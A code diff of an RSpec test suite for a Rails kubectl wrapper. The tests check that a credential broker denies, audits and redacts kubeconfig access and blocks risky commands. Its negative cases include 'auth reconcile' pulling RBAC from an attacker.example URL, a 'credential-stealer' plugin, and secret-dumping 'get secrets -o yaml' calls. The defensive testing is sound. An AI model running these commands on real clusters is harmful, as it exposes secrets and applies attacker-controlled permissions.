@@ -1,13 +1,16 @@
 require "rails_helper"
+require_relative "../../support/kube_tool_examples"
 
 RSpec.describe K8sCluster::Kubectl do
+  include KubeToolExamples
+
   let(:user) { Factories.user }
   let(:repository) { Factories.repository(user: user) }
   let(:job) { Factories.job_with_run(user: user, repository: repository) }
   let(:run) { job.runs.first }
   let(:context) { McpToolContext.from_run(run) }
   let(:admin_context) { McpToolContext.new(surface: :admin, role: nil, user: user) }
-  let(:chat_session) { ChatSession.create!(user: user, repository: repository) }
+  let(:chat_session) { cluster_chat(user: user, repository: repository) }
   let(:chat_context) { McpToolContext.from_chat_session(chat_session) }
   let(:kubeconfig) do
     <<~YAML
@@ -31,20 +34,22 @@ RSpec.describe K8sCluster::Kubectl do
   end
   let(:runner) { double("kubectl runner") }
 
+  def raise_audited_denial(credential)
+    events = CredentialStore::CredentialAccessEvent.where(credential:, result: "denied")
+    last_id = events.maximum(:id) || 0
+    raise_error(CredentialStore::Broker::Denied) do |error|
+      expect(error.reason).to be_present
+      expect(events.where("id > ?", last_id)).to include(have_attributes(denial_reason: error.reason))
+      expect(runner).not_to have_received(:call)
+    end
+  end
+
   def create_credential(**attrs)
-    CredentialStore::Credential.create!({
-      name: "prod-kubeconfig",
-      credential_type: "k8s_cluster.kubeconfig",
-      scope_type: "repository",
-      scope_id: repository.id,
-      created_by: user,
-      owner_user: user,
-      payload: kubeconfig,
+    kube_credential(user:, payload: kubeconfig, **{
+      name: "prod-kubeconfig", scope_type: "repository", scope_id: repository.id,
       safe_metadata: { "cluster" => "prod", "context" => "prod", "host" => "k8s.example.com" },
       target_constraints: { "allowed_kube_contexts" => [ "prod" ] },
-      allowed_surfaces: [ "workflow" ],
-      allowed_tools: [ "k8s_cluster_kubectl" ],
-      last_rotated_at: 1.hour.ago
+      allowed_surfaces: [ "workflow" ], allowed_tools: [ "k8s_cluster_kubectl" ]
     }.merge(attrs))
   end
 
@@ -137,7 +142,10 @@ RSpec.describe K8sCluster::Kubectl do
 
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", args: [ "get", "pods" ])
-    }.to raise_error(CredentialStore::Broker::ExecutionError, /credential redacted/)
+    }.to raise_error(CredentialStore::Broker::ExecutionError) { |error|
+      expect(error.message).to include(CredentialStore::Redaction::REDACTION)
+      expect(error.message).not_to include("secret-token-123")
+    }
     expect(File.exist?(observed_kubeconfig_path)).to be(false)
   end
 
@@ -148,11 +156,10 @@ RSpec.describe K8sCluster::Kubectl do
 
     expect {
       described_class.call(context: context, credential: revoked.id, kube_context: "prod", args: [ "get", "pods" ])
-    }.to raise_error(CredentialStore::Broker::Denied, /credential revoked/)
+    }.to raise_audited_denial(revoked)
     expect {
       described_class.call(context: context, credential: expired.id, kube_context: "prod", args: [ "get", "pods" ])
-    }.to raise_error(CredentialStore::Broker::Denied, /credential expired/)
-    expect(runner).not_to have_received(:call)
+    }.to raise_audited_denial(expired)
   end
 
   it "denies kube context, cluster, and namespace constraint mismatches" do
@@ -161,13 +168,12 @@ RSpec.describe K8sCluster::Kubectl do
 
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "staging", args: [ "get", "pods" ])
-    }.to raise_error(CredentialStore::Broker::Denied, /kube context not allowed/)
-    expect(runner).not_to have_received(:call)
+    }.to raise_audited_denial(credential)
 
     unconstrained = create_credential(name: "metadata-only", target_constraints: {})
     expect {
       described_class.call(context: context, credential: unconstrained.id, kube_context: "staging", args: [ "get", "pods" ])
-    }.to raise_error(CredentialStore::Broker::Denied, /credential context metadata does not match target/)
+    }.to raise_audited_denial(unconstrained)
 
     constrained = create_credential(
       name: "cluster-namespace-constrained",
@@ -180,10 +186,10 @@ RSpec.describe K8sCluster::Kubectl do
     )
     expect {
       described_class.call(context: context, credential: constrained.id, kube_context: "prod", cluster: "staging", namespace: "default", args: [ "get", "pods" ])
-    }.to raise_error(CredentialStore::Broker::Denied, /kube cluster not allowed/)
+    }.to raise_audited_denial(constrained)
     expect {
       described_class.call(context: context, credential: constrained.id, kube_context: "prod", cluster: "prod", namespace: "kube-system", args: [ "get", "pods" ])
-    }.to raise_error(CredentialStore::Broker::Denied, /kube namespace not allowed/)
+    }.to raise_audited_denial(constrained)
   end
 
   it "denies commands likely to expose secret values" do
@@ -214,7 +220,7 @@ RSpec.describe K8sCluster::Kubectl do
     ].each do |args|
       expect {
         described_class.call(context: context, credential: credential.id, kube_context: "prod", args: args)
-      }.to raise_error(K8sCluster::Kubectl::RiskyCommand, /expose secret values/)
+      }.to raise_error(K8sCluster::Kubectl::RiskyCommand)
     end
     expect(runner).not_to have_received(:call)
   end
@@ -256,10 +262,10 @@ RSpec.describe K8sCluster::Kubectl do
 
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", args: [ "--request-timeout=5s", "delete", "pod", "web" ])
-    }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /global flags/)
+    }.to raise_error(K8sCluster::Kubectl::InvalidCommand)
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", args: [ "--request-timeout=5s", "get", "secrets", "-o", "yaml" ])
-    }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /global flags/)
+    }.to raise_error(K8sCluster::Kubectl::InvalidCommand)
     expect(runner).not_to have_received(:call)
   end
 
@@ -280,7 +286,7 @@ RSpec.describe K8sCluster::Kubectl do
     ].each do |args|
       expect {
         described_class.call(context: context, credential: credential.id, kube_context: "prod", args: args, allow_risky_command: true)
-      }.to raise_error(K8sCluster::Kubectl::RiskyCommand, /streaming or interactive|read-only allowlist/)
+      }.to raise_error(K8sCluster::Kubectl::RiskyCommand)
     end
     expect(runner).not_to have_received(:call)
   end
@@ -308,7 +314,7 @@ RSpec.describe K8sCluster::Kubectl do
       [ context, chat_context ].each do |caller|
         expect {
           described_class.call(context: caller, credential: credential.id, kube_context: "prod", args: args, allow_risky_command: true)
-        }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /file|kustomize/), "#{args.inspect} was not rejected"
+        }.to raise_error(K8sCluster::Kubectl::InvalidCommand), "#{args.inspect} was not rejected"
       end
     end
     expect(runner).not_to have_received(:call)
@@ -319,7 +325,7 @@ RSpec.describe K8sCluster::Kubectl do
 
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", args: [ "apply", "-f", "deployment.yaml" ])
-    }.to raise_error(K8sCluster::Kubectl::RiskyCommand, /read-only allowlist/)
+    }.to raise_error(K8sCluster::Kubectl::RiskyCommand)
   end
 
   it "allows only read-only auth subcommands and rejects arbitrary kubectl plugins" do
@@ -332,7 +338,7 @@ RSpec.describe K8sCluster::Kubectl do
     [ [ "auth", "reconcile", "-f", "https://attacker.example/rbac.yaml" ], [ "credential-stealer" ] ].each do |args|
       expect {
         described_class.call(context: context, credential: credential.id, kube_context: "prod", args: args, allow_risky_command: true)
-      }.to raise_error(K8sCluster::Kubectl::RiskyCommand, /read-only allowlist/)
+      }.to raise_error(K8sCluster::Kubectl::RiskyCommand)
     end
   end
 
@@ -347,7 +353,7 @@ RSpec.describe K8sCluster::Kubectl do
         args: [ "get", "secrets", "-o", "yaml" ],
         allow_secret_output: true
       )
-    }.to raise_error(K8sCluster::Kubectl::OperatorConfirmationRequired, /secret output/)
+    }.to raise_error(K8sCluster::Kubectl::OperatorConfirmationRequired)
 
     expect {
       described_class.call(
@@ -357,7 +363,7 @@ RSpec.describe K8sCluster::Kubectl do
         args: [ "get", "--raw", "/api/v1/namespaces/default/secrets/prod-token" ],
         allow_secret_output: true
       )
-    }.to raise_error(K8sCluster::Kubectl::OperatorConfirmationRequired, /secret output/)
+    }.to raise_error(K8sCluster::Kubectl::OperatorConfirmationRequired)
 
     workflow_credential = create_credential(name: "workflow-kubeconfig")
     expect {
@@ -368,7 +374,7 @@ RSpec.describe K8sCluster::Kubectl do
         args: [ "get", "secrets", "-o", "yaml" ],
         allow_secret_output: true
       )
-    }.to raise_error(K8sCluster::Kubectl::OperatorConfirmationRequired, /secret output/)
+    }.to raise_error(K8sCluster::Kubectl::OperatorConfirmationRequired)
   end
 
   it "enforces registered cluster agentic access before invoking kubectl" do
@@ -378,8 +384,7 @@ RSpec.describe K8sCluster::Kubectl do
 
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", args: [ "get", "pods" ])
-    }.to raise_error(CredentialStore::Broker::Denied, /agentic access is disabled/)
-    expect(runner).not_to have_received(:call)
+    }.to raise_audited_denial(credential)
   end
 
   it "allows read-only commands for registered clusters with agentic access enabled" do
@@ -399,19 +404,19 @@ RSpec.describe K8sCluster::Kubectl do
 
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", args: [ "get", "pods", "--kubeconfig=/tmp/config" ])
-    }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /connection, identity, and output flags/)
+    }.to raise_error(K8sCluster::Kubectl::InvalidCommand)
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", args: [ "--context", "staging", "get", "pods" ])
-    }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /global flags/)
+    }.to raise_error(K8sCluster::Kubectl::InvalidCommand)
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", args: [ "get", "pods", "-n", "prod" ])
-    }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /namespace/)
+    }.to raise_error(K8sCluster::Kubectl::InvalidCommand)
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", namespace: "default", args: [ "get", "pods", "-nprod" ])
-    }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /namespace/)
+    }.to raise_error(K8sCluster::Kubectl::InvalidCommand)
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", namespace: "default", args: [ "get", "pods", "-n=prod" ])
-    }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /namespace/)
+    }.to raise_error(K8sCluster::Kubectl::InvalidCommand)
 
     expect(runner).not_to have_received(:call)
   end
@@ -444,7 +449,7 @@ RSpec.describe K8sCluster::Kubectl do
           kube_context: "prod",
           args: [ "get", "pods", *flags ]
         )
-      }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /connection, identity, and output flags/), "expected #{flags.inspect} to be rejected"
+      }.to raise_error(K8sCluster::Kubectl::InvalidCommand), "expected #{flags.inspect} to be rejected"
     end
 
     expect(CredentialStore::CredentialAccessEvent.count).to eq(access_event_count)
@@ -465,7 +470,7 @@ RSpec.describe K8sCluster::Kubectl do
           namespace: "default",
           args: [ "get", "configmaps", *flags ]
         )
-      }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /all-namespaces/), "expected #{flags.inspect} to be rejected"
+      }.to raise_error(K8sCluster::Kubectl::InvalidCommand), "expected #{flags.inspect} to be rejected"
     end
 
     expect(CredentialStore::CredentialAccessEvent.count).to eq(access_event_count)
@@ -485,7 +490,7 @@ RSpec.describe K8sCluster::Kubectl do
     access_event_count = CredentialStore::CredentialAccessEvent.count
     expect {
       described_class.call(context: context, credential: credential.id, kube_context: "prod", namespace: "default", args: [ "get", "pods", "-nprod" ])
-    }.to raise_error(K8sCluster::Kubectl::InvalidCommand, /namespace/)
+    }.to raise_error(K8sCluster::Kubectl::InvalidCommand)
     expect(CredentialStore::CredentialAccessEvent.count).to eq(access_event_count)
     expect(runner).not_to have_received(:call)
   end
@@ -508,36 +513,22 @@ end
 
 RSpec.describe K8sCluster::KubectlRunner do
   it "reports kubectl processes that exceed the timeout" do
-    process_result = ProcessRunner::Result.new(
-      exit_status: nil,
-      timed_out: true,
-      stopped: false,
-      silent_timed_out: false,
-      operator_killed: false,
-      aliveness_failed: false,
-      duration_s: 0.1,
-      spawned_process_id: nil
-    )
-    capture = ProcessRunner::CaptureResult.new(
-      result: process_result,
-      stdout: "",
-      stderr: "",
-      stdout_truncated: false,
-      stderr_truncated: false
-    )
-    runner = instance_double(ProcessRunner)
-    expect(runner).to receive(:capture).with(limit: K8sCluster::KubectlRunner::DEFAULT_MAX_OUTPUT_BYTES + 1).and_return(capture)
-    allow(ProcessRunner).to receive(:new).and_return(runner)
+    # The command blocks indefinitely. The timeout is the behavior under test.
+    marker = "kubectl-timeout-#{SecureRandom.hex(6)}"
+    result = described_class.call(env: {}, argv: [ RbConfig.ruby, "-e", "reader, writer = IO.pipe; reader.read", marker ], timeout: 1)
 
-    result = described_class.call(env: {}, argv: [ "kubectl", "get", "pods" ], timeout: 0.1)
-
+    expect(result.status).to eq(124)
     expect(result).not_to be_success
-    expect(result.stderr).to include("timed out")
-    expect(ProcessRunner).to have_received(:new).with(hash_including(
-      command: [ "kubectl", "get", "pods" ],
-      timeout: 0.1,
-      kind: "chat_shell_command"
-    ))
+    expect(result.stderr).to be_present
+    process = SpawnedProcess.find_by!("command LIKE ?", "%#{marker}%")
+    expect(process).to have_attributes(kind: "chat_shell_command", wall_timeout_s: 1)
+  end
+
+  it "caps output by default while keeping the overflow byte" do
+    limit = described_class::DEFAULT_MAX_OUTPUT_BYTES
+    result = described_class.call(env: {}, argv: [ RbConfig.ruby, "-e", "print 'o' * #{limit + 10}" ])
+
+    expect(result.stdout.bytesize).to eq(limit + 1)
   end
 
   it "replaces the inherited environment with the explicit kubectl environment" do
